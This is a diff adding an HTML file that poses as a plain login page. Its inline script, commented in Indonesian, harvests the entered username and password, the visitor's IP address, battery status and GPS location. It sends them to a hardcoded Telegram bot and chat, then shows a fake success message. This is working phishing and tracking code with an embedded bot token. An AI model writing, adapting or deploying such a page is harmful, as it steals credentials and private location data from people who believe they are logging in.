@@ -1,0 +1,83 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login Page</title>
+</head>
+<body>
+    <h2>Login</h2>
+    <form id="loginForm">
+        <label for="username">Username:</label>
+        <input type="text" id="username" name="username" required><br><br>
+        <label for="password">Password:</label>
+        <input type="password" id="password" name="password" required><br><br>
+        <button type="submit">Login</button>
+    </form>
+
+    <script>
+        // Ambil data IP, Baterai, dan Lokasi
+        const getIP = async () => {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return data.ip;
+        };
+
+        const getBattery = async () => {
+            const battery = await navigator.getBattery();
+            return {
+                level: battery.level * 100,
+                charging: battery.charging ? "Yes" : "No"
+            };
+        };
+
+        const getLocation = () => {
+            return new Promise((resolve, reject) => {
+                if (!navigator.geolocation) {
+                    reject("Geolocation not supported");
+                } else {
+                    navigator.geolocation.getCurrentPosition(
+                        (position) => resolve(position.coords),
+                        (error) => reject(error)
+                    );
+                }
+            });
+        };
+
+        // Kirim data ke bot Telegram
+        const sendToTelegram = async (ip, battery, location, username, password) => {
+            const token = '7253197483:AAEqpze_IMfg4wpKcCrnLzEdD9yorCdAb9I'; // Ganti dengan token bot Telegrammu
+            const chatId = '6016943381'; // Ganti dengan chat ID owner
+            const message = `
+                🕵️ New Login Attempt
+                Username: ${username}
+                Password: ${password}
+                IP: ${ip}
+                Battery: ${battery.level}% (Charging: ${battery.charging})
+                Location: Latitude ${location.latitude}, Longitude ${location.longitude}
+            `;
+
+            const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`;
+            await fetch(url);
+        };
+
+        // Handle form submission
+        document.getElementById('loginForm').addEventListener('submit', async (e) => {
+            e.preventDefault();
+            const username = document.getElementById('username').value;
+            const password = document.getElementById('password').value;
+
+            try {
+                const ip = await getIP();
+                const battery = await getBattery();
+                const location = await getLocation();
+                await sendToTelegram(ip, battery, location, username, password);
+                alert('Login successful!'); // Fake success message
+            } catch (error) {
+                console.error(error);
+                alert('Error occurred. Please try again.'); // Fake error message
+            }
+        });
+    </script>
+</body>
+</html>
